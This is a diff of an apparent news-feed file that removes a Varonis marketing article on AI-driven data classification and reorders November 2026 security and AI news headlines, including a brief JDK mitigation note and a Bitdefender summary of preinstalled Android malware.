-
-How to make AI classification accurate
-
-Before AI-powered data classification can drive security outcomes, it must first be correct. Accuracy isn’t a single feature, but instead the product of reading data completely, in real time, and understanding it in a greater operational context.
-
-Let’s review the three C’s of accurate AI classification:
-
-1. Complete
-
-Analyzing a sample of a data set or only a portion of an environment creates blind spots. Those blind spots skew every downstream decision, from risk scoring to exposure remediation.
-
-That is why Varonis takes a comprehensive approach to classification, scanning every file within the configured classification scope rather than limiting discovery to a subset of files. By scanning at greater depth and volume, Varonis reduces blind spots and builds a more complete view of sensitive data across the environment.
-
-Completeness also extends across content types. Varonis classification spans structured, unstructured, and semi-structured data, while AI Classification adds deeper understanding of unstructured and semi-structured content. This includes formats such as documents, PDFs, presentations, spreadsheets, text files, and logs that can historically create visibility gaps for security teams.
-
-2. Current
-
-Data is never static. It's created, moved, and changed constantly. Having visibility that runs on a schedule means that your view of data is out of date the moment something changes. Having a real-time view of your sensitive data is even more critical when a cyber-attack can move from initial entry to stolen data in as fast as an hour.
-
-Varonis uses true incremental scanning to analyze new or changed content in near real time, so your visibility remains current without rescanning old data. Newly created sensitive data, permission changes, and emerging exposures are reflected quickly enough to trigger an automated remediation policy when you need it. A periodic rescan can’t accomplish this.
-
-3. Contextual
-
-Once you have a complete, current view of all your sensitive data, adding context ensures that classification results are accurate, actionable, and explainable.
-
-Context provided by Varonis AI Classification is two-pronged. First, classification results are contextualized with insights unique to your organization to better inform sensitivity labels and explain where results came from with no training required.
-
-Secondly, the classification results also inform other security efforts, such as access control, activity monitoring, and automated remediation. We’ll explore in greater detail later how context drives both the explainability of classification results and security operations.
-
-The 4 dimensions of AI data classification
-
-Varonis classifies your data completely, continuously, and with greater context without manual intervention, even at multi-petabyte scale.
-
-Varonis AI Classification includes four components that explain what the data is, why it matters, and who's involved. It's this insight that drives risk prioritization, faster remediation, and automations that don’t break operations. Let’s explore the dimensions.
-
-1. Data Class
-
-Data Class provides the foundation for identifying and categorizing sensitive content into structured types. Varonis:
-
-Identifies sensitive data, including PII, PHI, financial records, credentials, and regulated data.
-
-Pinpoints where sensitive data exists and where it may be at risk.
-
-Identifies exposed secrets such as API keys, tokens, and credentials hidden within unstructured content, where regex-based detection has historically struggled.
-
-Example: A finance team stores a spreadsheet of vendor payment details alongside routine budget files. Data Class identifies the bank account and routing numbers within it as financial data, flagging the file as sensitive even though it lives in a folder with dozens of otherwise low-risk documents.
-
-2. Data Subject
-
-Two files can carry the same sensitivity label and still represent very different levels of risk, depending on whose data it is. By classifying the data subject, Varonis:
-
-Identifies business function, ownership, and operational criticality.
-
-Distinguishes sensitive-but-low-impact from sensitive-and-business-critical.
-
-Includes higher-confidence person-name entity detection, sharpening precision for privacy, compliance, and investigation use cases.
-
-Example: An insider leaving the company downloads files. Data subject adds context specifying that the sensitive files are customer contracts and product roadmap data.
-
-3. Data Topic
-
-A keyword can't tell you what a document is actually about. Treating every instance of a term or pattern as equally sensitive creates noise instead of insight. With Data Topics, Varonis:
-
-Defines subject matter and intent, including whether it pertains to M&A, payroll, source code, customer contracts, and other domain-specific themes.
-
-Learns language and topics unique to each customer's own environment, without manual tuning.
-
-Can flag a file as sensitive from meaning alone — no keyword or format match required.
-
-Calibrates sensitivity to each organization's own industry, geography, and business activity.
-
-Example: The word "sodium" could relate to fertilizer ingredients or a medical patient record. Without evaluating surrounding content, there's no way to know which — and if it's the latter, that implicates PHI/HIPAA and SSNs.
-
-4. Classification Enrichment
-
-As we’ve discussed, data classifications without greater context limit results to insights rather than delivering outcomes. Grounding your sensitive data in its relationship to your business and security operations enables more actionable intelligence and answers the question, “Why should I care about this right now?”
-
-By enriching classifications, Varonis:
-
-Augments findings with access, activity, and risk signals.
-
-Correlates sensitivity to exposure level, usage patterns, and policy violations.
-
-Continuously updates enrichments as data, access, and usage evolve.
-
-Example: Two files are classified as sensitive Business and IP data related to a pending acquisition. Both contain the same information and receive the same classification result. Classification enrichment reveals that one file is locked down to a small legal team, while the other is accessible to hundreds of employees via inherited group permissions and has been downloaded multiple times recently. The classification is identical, but the risk is not.
-
-How Varonis is different
-
-Subject, Topic, Class, and Context signals often live across fragmented, asset-first views, making it hard to answer questions like "Where does GDPR regulated data live across my whole estate?" without piecing together multiple reports.
-
-Varonis' Data Classification Inventory combines all four components — Subject, Topic, Class, and Classification Enrichment — into one data-centric view of what data is, why it matters, who can access it, and how it's used. Teams can start with why the data matters or data class, then drill straight into the affected assets.
-
-Where data discovery or DSPM tools often stop at a label, Varonis uses classification to drive threat detection, exposure analysis, and automated remediation across the entire data estate.
-
-Making AI data classification explainable
-
-Using AI to classify data is only useful if you can trust it, and trust requires explainability and the ability to verify results.
-
-Many tools can use AI to read and classify content but don’t offer a way to verify its accuracy or the reasoning behind it. If you can't understand why data was classified a certain way, you can't confidently act on it. Explainability turns AI-powered data classification from a black box into intelligence that can be verified, trusted, and operationalized across governance, threat detection, and remediation workflows.
-
-Varonis provides transparent, human-readable reasoning behind every AI classification, so you know exactly where it came from. This includes:
-
-What was detected: Patterns, entities, topics, with specific text highlighted and underlined in context.
-
-How it was determined: AI inference, deterministic match, or both, with human-readable descriptions explaining the rationale.
-
-Why it matters: Exposure, access, business criticality.
-
-Every result is auditable for compliance, defensible under scrutiny, and verifiable.
-
-Going back to the sodium example: without explainability, a user may see a classification result on the term "sodium" but have no way to determine whether it relates to agricultural fertilizer data or a patient’s medical record. Varonis surfaces the exact source text and surrounding context that drove the result, allowing users to quickly validate whether the classification is tied to a healthcare record or another use of the term entirely.
-
-Varonis believes in building a classification engine that is accurate from the start, which is why we invest in extraction and OCR quality, ensuring that even inconsistent or hard-to-parse files are read reliably.
-
-How to turn data classification into security outcomes
-
-Once you’ve established a complete, current, and contextualized AI Classification engine that you can trust, the final piece is turning that visibility into outcomes. For most solutions, classification is the endpoint. For Varonis, it's the starting point.
-
-Varonis turns classification into outcomes by integrating classification intelligence directly into:
-
-Risk prioritization: Sensitivity + exposure + activity = determines real risk.
-
-Automated remediation: Fix overexposed data, revoke unnecessary access, and enforce least privilege, with enough historical context to verify it won’t break a business process.
-
-Threat detection: Behavioral analytics on classified data surfaces real threats.
-
-Governance workflows: Policy enforcement, access reviews, retention management.
-
-Let’s see what that looks like in practice. A due diligence file for an unannounced acquisition sits in a shared drive. Varonis AI Classification identifies it as sensitive Business and IP data based on its content. Varonis flags it as overexposed to an organization-wide group. Later on, it detects a user account accessing the file from a location it has never logged in from before. Because Varonis correlates all these signals together, the activity is immediately prioritized as high risk. This enables investigation and response through either automation, guided remediation, or Varonis MDDR.
-
-It might take three separate tools to identify sensitive data, discover that it's overexposed, and monitor for access from an unusual geolocation. Varonis does all three, correlates the intelligence together, and takes automated action to reduce risk. Without all these ingredients woven together, you're getting fragments of intelligence, not the bigger picture and actionable risk reduction.
-
-Data residency and privacy
-
-Varonis provides full transparency into its AI classification models while preserving data residency.
-
-When AI analysis is needed to understand a file's meaning, only a sample of its content is sent to the Varonis cloud environment. That sample is encrypted in transit and processed solely to generate a classification result. That sample is not stored, and once a file has been classified, it isn't reprocessed on future scans. Customer data is never used to train Varonis AI models.
-
-In cases where organizations have regulatory constraints that require their data to remain within their perimeter, Varonis offers local deployment, with models run in the customer's environment. Rather than treating customer content as training material, Varonis uses it to generate classifications, metadata, and security insights that remain under the customer's control.
-
-This architecture offers both a fast time-to-value for the default managed model and an option for privacy-sensitive use cases.
-
-Varonis AI Classification: using context to drive outcomes
-
-Accurately discovering and understanding sensitive data is important. It’s the foundation. But reading data well was never the hard part. The catalyst in turning classification intelligence into security outcomes is context: knowing who has access, whether data is overexposed, why the data matters to the business, and whether action can be taken automatically and safely. With context and explainability, data classification can deliver real outcomes: a reduced blast radius and threat prevention. Varonis AI Classification is best-of-breed and goes beyond intelligence to deliver accurate, explainable, and actionable results at scale.
-
-That’s the outcome Varonis AI Classification is built to deliver.
 
 ### [An updated Clairic and Clairic-flash are now open-weight, from the new Workers AI Superintelligence team](https://blog.cloudflare.com/open-clairic/)
 2026-11-18 · Cloudflare Blog · Cloudflare
@@ -140149,23 +138631,14 @@ Only a continuous approach to risk monitoring and improvement will do, the NAO a
 
 “Whilst it has made good progress, the government must now put risk management at the heart of how it plans, spends and delivers, making sure that senior leaders are equipped to spot vulnerabilities early and to take well-manged risks to improve public services. This will become ever more important as more decisions and public spending are devolved.”
 
+### [11 Red Team & Adversary Emulation Services: The 2026 Buyer’s Verdict Guide](https://news.google.com/rss/articles/CBMiY0FVX3lxTFBIS0IyWjY2MGxIZzk0blpld2xrbk10eTgzRWhmM2ZWemg1c19WSDBPX3ZMRVQ0WWRsSTlpRmp2TnB5TTBMRE5pR1c4YzZQakpFT1c2cXIzTkdraUJWWGRhc0Zqd9IBaEFVX3lxTE9qTG1pZFJPeUE3OC1jQzJHRmd3djc4WVVncXN4WTB5cnFoNWZlZGpPbm5PN1AxLVpHcEN3RVN4d3BfdGJnbXVROTFkX1ZUa29ieFRpSk1TWE55eWhOZm9kY21fRFRsN2lB?oc=5)
+2026-11-18 · Google News: NCC Group · NCC Group
+
 ### [From Digital Access to Physical Disruption: The OT Playbook We Keep Seeing](https://news.google.com/rss/articles/CBMikwFBVV95cUxOcEFsdW9XWTBNR2piYjZ6Qm9ZZ1Y4VXlvWnZ0LUM5YzVGUm04MXVCYW1SMzZIT1BTWTNLNzlPNzJzZGJDS2VvRHFzbUxKV2NneTZaSk9LNmJOek1xNUx5RzJjandnZUZwUXg0NjFxbXcyX1BZT2FraVBTZWtqUk1WRXZ3aXgyU3dPam11bFBGTmtyZXc?oc=5)
 2026-11-18 · Google News: Trellix · Trellix
 
 ### [Mississippi Senator-elect Colom urges Nike to gift all US valedictorians](https://news.google.com/rss/articles/CBMiogFBVV95cUxOSlBMaFJsa25KanA2UEZaU04yRWhsdUJwNmh5UENoNllIRjlsMEFzenBCX182OHhWWDAzbnFFSUlKWm1zemVoejh0S3NYUWVmNDFJLUVMOUxQSUEwYVdUaERLOURsNjRPMVZ1aDRDS2xJbVN1REtTTk1YTHozbDFnNmJ5NkZRSmhKc3lSdU5tVGVkMnBzamhtU3psUUxxdHlQN3c?oc=5)
 2026-11-18 · Google News: SonicWall · SonicWall
-
-### [11 Red Team & Adversary Emulation Services: The 2026 Buyer’s Verdict Guide](https://news.google.com/rss/articles/CBMiY0FVX3lxTFBIS0IyWjY2MGxIZzk0blpld2xrbk10eTgzRWhmM2ZWemg1c19WSDBPX3ZMRVQ0WWRsSTlpRmp2TnB5TTBMRE5pR1c4YzZQakpFT1c2cXIzTkdraUJWWGRhc0Zqd9IBaEFVX3lxTE9qTG1pZFJPeUE3OC1jQzJHRmd3djc4WVVncXN4WTB5cnFoNWZlZGpPbm5PN1AxLVpHcEN3RVN4d3BfdGJnbXVROTFkX1ZUa29ieFRpSk1TWE55eWhOZm9kY21fRFRsN2lB?oc=5)
-2026-11-18 · Google News: NCC Group · NCC Group
-
-### [Research acceleration: The jagged frontier](https://openai.com/index/research-acceleration-jagged-frontier)
-2026-11-18 · OpenAI Blog
-
-### [Inside the Codex sandbox](https://openai.com/index/inside-the-codex-sandbox)
-2026-11-18 · OpenAI Blog · Bitdefender
-
-### [How Sumitomo Life’s leaders helped teams adopt ChatGPT Enterprise](https://openai.com/business/customer-stories/sumitomo-life)
-2026-11-18 · OpenAI Blog
 
 ### [Accenture (ACN) Joins 40 Plus Organizations In AI Transparency Initiative](https://news.google.com/rss/articles/CBMilgFBVV95cUxPWFMzalRNNzNxZ3pvMi1rejJFUnZQLUNvQUpaZTZlT2lEOWxZT2doRVpBLXRvTll3UUM2d3o3SDduR19HOVRJM21MbTJyOXJFbERMRk1vc09SSFNMTUpraHRIU2E2U2hlVmRELWFOakU5SDhOQUs4Z2k3YU1jWmJ2bG1oQy04cGNNcHRueEVmaWFOeFNWY0E?oc=5)
 2026-11-18 · Google News: Accenture · Accenture
@@ -140175,6 +138648,15 @@ Only a continuous approach to risk monitoring and improvement will do, the NAO a
 
 ### [Booz Allen Hamilton beats out five to win $46M Navy DUSN(M) ITD IT Support Services task](https://news.google.com/rss/articles/CBMirwFBVV95cUxPVXhwRWpXTXJfdzhlekhtY0FPcnF6N3NOcUlSODg4c0lGcHBmZXpPUVowTjNWT1owc093MHA2akpOQngtTmdWS00zZUVoT25SNmFNNHVMYmdXV1pCcUFuX0V3dUxDZV9IWFppbXVkb1Q0Z1dUdVdLejdVdWp3TlJiZ0NCb0RMVDdpcWlDemU3bVppS1gwNHBYMGJlcGQyelMxem14UlRrUFd3RWNaSnI0?oc=5)
 2026-11-18 · Google News: Booz Allen Hamilton · Booz Allen Hamilton
+
+### [Research acceleration: The jagged frontier](https://openai.com/index/research-acceleration-jagged-frontier)
+2026-11-18 · OpenAI Blog
+
+### [Inside the Codex sandbox](https://openai.com/index/inside-the-codex-sandbox)
+2026-11-18 · OpenAI Blog · Bitdefender
+
+### [How Sumitomo Life’s leaders helped teams adopt ChatGPT Enterprise](https://openai.com/business/customer-stories/sumitomo-life)
+2026-11-18 · OpenAI Blog
 
 ### [Managing frontier AI risk: From training to deployment](https://openai.com/index/managing-frontier-ai-risk)
 2026-11-18 · OpenAI Blog
@@ -140219,12 +138701,6 @@ Join Club TWiT for Ad-Free Podcasts!Support what you love and get ad-free audio 
 Tech: What Is Formal Code Verification and Why Does it Matter After Major Service Outages?
 
 Transcripts: Security Now 1105 transcript
-
-### [Le Groupe Figaro and OpenAI partner to bring Le Figaro journalism to ChatGPT](https://openai.com/index/le-groupe-figaro-and-openai-announce-partnership)
-2026-11-18 · OpenAI Blog
-
-### [Advancing chip design with OpenAI models](https://openai.com/index/advancing-chip-design-with-our-models)
-2026-11-18 · OpenAI Blog
 
 ### [Announcing the Sysdig MCP Server for Monitoring](https://webflow.sysdig.com/blog/announcing-the-sysdig-mcp-server-for-monitoring)
 2026-11-18 · Falco / Sysdig Blog · Falco / Sysdig
@@ -140390,6 +138866,12 @@ If you can’t patch or restart right away, set -XX:-UseBASE64Intrinsics as a st
 If you want to rule things out quickly: ARM64 machines (Apple Silicon and AWS Graviton, for example), x86 machines without AVX-512 VBMI, Java 11, and standard OpenJDK 8 are not affected. The bug needs both the affected JDK and the matching CPU feature.
 
 Pay particular attention if you run Keycloak, Jira, Confluence, Artifactory, Jenkins, or PingFederate, since those are the products called out as exposed pre-authentication. Post-auth exposure has also been flagged for Kafka, Solr, Elasticsearch, Gerrit, and Spinnaker.
+
+### [Le Groupe Figaro and OpenAI partner to bring Le Figaro journalism to ChatGPT](https://openai.com/index/le-groupe-figaro-and-openai-announce-partnership)
+2026-11-18 · OpenAI Blog
+
+### [Advancing chip design with OpenAI models](https://openai.com/index/advancing-chip-design-with-our-models)
+2026-11-18 · OpenAI Blog
 
 ### [Cleared for takeoff, pending a software update.](https://www.thecyberwire.com/podcasts/daily-podcast/2679/notes)
 2026-11-17 · CyberWire Daily
@@ -140705,20 +139187,20 @@ This blog is for boards of organisations that monitor their systems for cyber th
 ### [Black Hat India 2026 Makes a Landmark Debut in Bengaluru, Bringing the Global Cybersecurity Community to India](https://news.google.com/rss/articles/CBMi_AFBVV95cUxNUzZsanYydG9ORFhrMkR2Y00zY2VyUTJaTWk5NFZ5VXdQc3J5Rlp3bTNGNjItNkMwU2x6TFctdWNzY3dUQzhpVGFVYmF1WVlNeGVzSHV4RXFtX2pwLUtQWmo2VGxxZnB0dW84TWduOU5Vb1lRc3FQa1J5UjJxNFFjR2ItdmgtZ0tqVGQ0R1I3WjJiOUJUTTdSN3VBM0FHbXhLWmEyTGNucDB1NGYtSG9ZZ2YxWTZaa3Qtd0NWb09oQk1lNGczb214eFpBcTlNSVYyUldIYU9aN3o5UEY3ZU5LalM3aGNjQ2E4YW10WTdBZG5MOFdtTy1wdnlTeko?oc=5)
 2026-11-17 · Google News: Kudelski Security · Kudelski Security
 
-### [Tanium Honors Top Global Partners for Growth and Innovation at Converge 2026](https://news.google.com/rss/articles/CBMinwFBVV95cUxQVXRxWTZpSlg5ZkJhWE1Pc2lmRUh1X2VGc0tjUEpIVV8zNDN6N09SN2hVTkZvQmVnX0Q3TDZmenE3RUJUV3laQmVPazZtNVBETEJRbHBDS0RVV2ttdEY1RHlGZnhFMWRrdFlqaEp6LTVDbjFzN3lIYUJPYU1DZFJhUkhVd0pfNnRSM2txd2hmQjA3RUhMb3NlOFRFRXoySzA?oc=5)
-2026-11-17 · Google News: WWT · WWT
-
-### [Microsoft Makes Windows More Secure With New Kernel Protection and Faster Updates](https://news.google.com/rss/articles/CBMirAFBVV95cUxNSDcxNzBheC14Y01mOFE2dzZsRDRGT3JMX2xmb2QxczRhOG8yck0xSWt2SkR0WUZiYjlIZk9pSnEyZzhUNUdJWU5aT3lVWFVhRC1BT3J4Z3M0MWJmVkxqdUFjZ1lwN3lrSXVZWXVUV2F4WTFKVWloUXdqa3NKVFhIVHNxcWl2TzE5blpxaEdjdl9QN2JMY3F0QzdXYVlvYlZ2WWl0bWtlUm9DN09I?oc=5)
-2026-11-17 · Google News: Trellix · Trellix
-
 ### [Cybersecurity experts share tips to prepare for major technology outages](https://news.google.com/rss/articles/CBMingFBVV95cUxOMTh0bzIteWZkQmJSQWNEMlFLZzlxOTA0aE8ySFVIRl9BNXVPOHB4SEdKZnVUOF9KcjBSTDlGemlEVDFKd2VSVDByYVU0X2lJdThPNWdFTG1mOXhWbHJQZXNTUWprdnZmWHExcVQ1VGlFWEF3WHRfMXNYSWdaN1UwWGg3bk9QUTdrYk9Hcmt1QmQ4OEtITTU2VEl6MFlkUQ?oc=5)
 2026-11-17 · Google News: Optiv · Optiv
+
+### [Tanium Honors Top Global Partners for Growth and Innovation at Converge 2026](https://news.google.com/rss/articles/CBMinwFBVV95cUxQVXRxWTZpSlg5ZkJhWE1Pc2lmRUh1X2VGc0tjUEpIVV8zNDN6N09SN2hVTkZvQmVnX0Q3TDZmenE3RUJUV3laQmVPazZtNVBETEJRbHBDS0RVV2ttdEY1RHlGZnhFMWRrdFlqaEp6LTVDbjFzN3lIYUJPYU1DZFJhUkhVd0pfNnRSM2txd2hmQjA3RUhMb3NlOFRFRXoySzA?oc=5)
+2026-11-17 · Google News: WWT · WWT
 
 ### [11 Penetration Testing Companies: The 2026 Buyer’s Verdict Guide](https://news.google.com/rss/articles/CBMic0FVX3lxTFBPZjZWcnV0STFRVWNRaU9BNmtZUENxdzRSeEpVQXlWRnlBUmtJSkhrQllkY3hXaGliOHJiNmNfb1plWVRxS3FmLTZ3UHR0cFg0a0REQ29OTGd1YUhqZUNUT0xjTFJqMkIwRHptZjV2bjZlUXfSAXhBVV95cUxNeTVuN2RpbW9MWjN0MU9mdFVpRTNwSzJ1b0czVGRuclRJR2lQbzNqN0MxdC11M2hhcThieUR0M3hDcm5Va05ZbldRZVE1S2hNRkVEdVZ3N2owR0hodUVtRTdGRjkwdF8wSGtBTGRTUlF6NFFydnpnRXc?oc=5)
 2026-11-17 · Google News: NCC Group · NCC Group
 
 ### [Government slammed for ‘complacent’ cyber resilience stance as MPs warn UK is unprepared for future threats](https://news.google.com/rss/articles/CBMi0gFBVV95cUxObmVJazB0c2l0SHJrWkloc0xfXzBGZ0FRR192ZTJRSjF1M0hxVjNsMGd5ZzNCUXN3SlQzXzJwbXZPUjBVbE5BLS0xa0VPeE5PRHktWXloR2FTYkdfbWR5WENUOG5wejVzWXRIbk4zalBDQWpBV01IV3FlUENFMGZOd1JvWG53YjJTWHVHSExrY2dySWJpMTVyMEFObHpmTnBvVlhoSkhRNDBzSEVIM1Zfb2o4N3gxZlE5a00yYkNya09ud2NTUGRLYkV1Wl8xdGpmYnc?oc=5)
 2026-11-17 · Google News: NCC Group · NCC Group
+
+### [Microsoft Makes Windows More Secure With New Kernel Protection and Faster Updates](https://news.google.com/rss/articles/CBMirAFBVV95cUxNSDcxNzBheC14Y01mOFE2dzZsRDRGT3JMX2xmb2QxczRhOG8yck0xSWt2SkR0WUZiYjlIZk9pSnEyZzhUNUdJWU5aT3lVWFVhRC1BT3J4Z3M0MWJmVkxqdUFjZ1lwN3lrSXVZWXVUV2F4WTFKVWloUXdqa3NKVFhIVHNxcWl2TzE5blpxaEdjdl9QN2JMY3F0QzdXYVlvYlZ2WWl0bWtlUm9DN09I?oc=5)
+2026-11-17 · Google News: Trellix · Trellix
 
 ### [PwC awarded $47M HUD GNMA Securitized Transaction Financial Advisor support task](https://news.google.com/rss/articles/CBMipwFBVV95cUxQSDVJUk10azBrRHdNM3Yza2dpUlpWbnVRRExfdzloTXBwWmQ5RlU1RVJkdU5mMkF4bjlyTTJaT0trWmpmYWxraDMxTkdad0tWRzE2SDRCSVdLTUI2aEU3aUdPMzd0SmNQbWZtYjFKaFkxcndSYnk2am9NZ092NGI5cVVZNk1SVGlLRGU4MU5kbHhfck5TT2pTQ1NvU1cyWno3eG52VEJVZw?oc=5)
 2026-11-17 · Google News: PwC · PwC
@@ -141239,14 +139721,14 @@ The group said it would still track whether bugs were fixed, but that fix status
 ### [From cybersecurity to governance, enterprises aren’t dealing with AI risk](https://news.google.com/rss/articles/CBMiogFBVV95cUxQbjBCR1Z3d3hXMENlY19JNFlMYTNhQ2x4WjdSQ0UxWUNGdVpoRVdxOVUzU0t5ZlpfcGt5U2plNTA1bEI2MHJadzZsRGM0Qmo2ZE15TnJXbjZyQTA5MGVOeFpvQkZFZjZHT1dRaFFMRUlvRzZwTkFhNHNxWTZFcjVJSURhUEJsZWxvbjhnTVoyOWE5Y2VMaUl4NU5oMHI1a29rZkE?oc=5)
 2026-11-16 · Google News: NCC Group · NCC Group
 
-### [Our first phase of embedded assessments](https://openai.com/index/our-first-phase-of-embedded-assessments)
-2026-11-16 · OpenAI Blog
-
 ### [Region needs common AI rules to power trade, Deloitte says ahead of Apec](https://news.google.com/rss/articles/CBMitwFBVV95cUxPajd0QWtZbGRBbjZ1UjI4QlN0VUFkQjB5V2lMUnptazRpZ2VPbkFWcE5CY2FnUEhCM1hsVXh6TE4tQW9aZ0J3RkJjbjRES2ZVeGJ5MnlENFFTbzc1dUxlaGhMN2VablRuemZRWnhnSFRhOHVEMVpycU9FMWliVlZidV9RNXhGUUNRNkY3TGE1c2QxMDN2U3pxcXRjeWtacVF1N3ZCbHVVaWZWSFlCSmZaRjBUbk03QVXSAbcBQVVfeXFMUENoTjl4aGkzTWJQTUlMeFFfTWJPaDE0cEsyR2JsZF93VTBVT3pQajNZazFwOFE0QkxrX2JTdlh5M2Z2NENYMXBDQk5uWHFHZ2ZCUFNZTktvd3ZpeWc5WVZ4U1N0WGF6cGhlQnp1dzhVU1FjTnFHNXk1Yk5KQzc2dGdfUm9XRlpwX3Y1LV9tZ3dxTW02TUI0NXpJdk5sZ0J0aUZlaVNUY0gyeE5SR2Y3SHUyZWdvRE04?oc=5)
 2026-11-16 · Google News: Deloitte · Deloitte
 
 ### [EY-Parthenon forecasts US deal volume to stabilize at historically high levels in 2027, edging up 2% after three years of double-digit growth](https://news.google.com/rss/articles/CBMixwFBVV95cUxPS0JaTDBvZURhQ0ljYnlTR1pOMU02Y05OeVNjZThmZ2FNMGlmZmVQeW53WWlnMU1hTVRxb1BYd0hiSUh0RmZKNF9KWWtQenNSUFZ3MUR2Wk0wRUEwYUVCS2JPYjlGWGtwcnlJVVRZVWE5SmxmN0Q2dUZEWGU1RnhMc2g4dUxmZEJlbUxpNkttZEtwdm5WRVhoaFZvWUNRMEI3TFFQQ2dYWkM2WEJsYVJjVzh3MmJCdDJpank2akEwV0E4Tl9DVnhJ?oc=5)
 2026-11-16 · Google News: EY · EY
+
+### [Our first phase of embedded assessments](https://openai.com/index/our-first-phase-of-embedded-assessments)
+2026-11-16 · OpenAI Blog
 
 ### [Weekly Update 530: Email Dependencies & Apps](https://www.troyhunt.com/weekly-update-530/)
 2026-11-16 · Troy Hunt
@@ -142160,19 +140642,6 @@ juntei v1.1.0 – CODE BLUE Release
 Yaniv Radunsky
 
 DFIR Companion Detection rules rules-2026.11.12.2
-
-### [A little something extra comes preinstalled. (Research Saturday)](https://thecyberwire.com/podcasts/research-saturday/450/notes)
-2026-11-14 · CyberWire Daily
-
-> The malware operates with system-level privileges, allowing attackers to silently install and remove apps, commit ad and click fraud, collect device information, and turn...
-
-Today ⁠Cristian Silviu Stahie⁠, Security Analyst from ⁠Bitdefender⁠, joins to discuss their work on The phone was compromised before the user turned it on: the rise of Midnight Mimosa. Bitdefender researchers have uncovered a malware campaign dubbed Midnight Mimosa that comes preinstalled on low-cost Android devices, compromising phones before users even turn them on.
-
-The malware operates with system-level privileges, allowing attackers to silently install and remove apps, commit ad and click fraud, collect device information, and turn infected phones into residential proxy nodes for botnets. Researchers also identified 13 apps on Google Play sharing the same malicious code and infrastructure, highlighting how the campaign reaches users through both compromised device firmware and seemingly legitimate apps.
-
-The research and executive brief can be found here:
-
-⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠⁠The phone was compromised before the user turned it on: the rise of Midnight Mimosa
 
 ### [Why fair financing matters for economic mobility](https://www.mckinsey.com/institute-for-economic-mobility/overview/why-fair-financing-matters-for-economic-mobility)
 n/d · McKinsey Insights · McKinsey
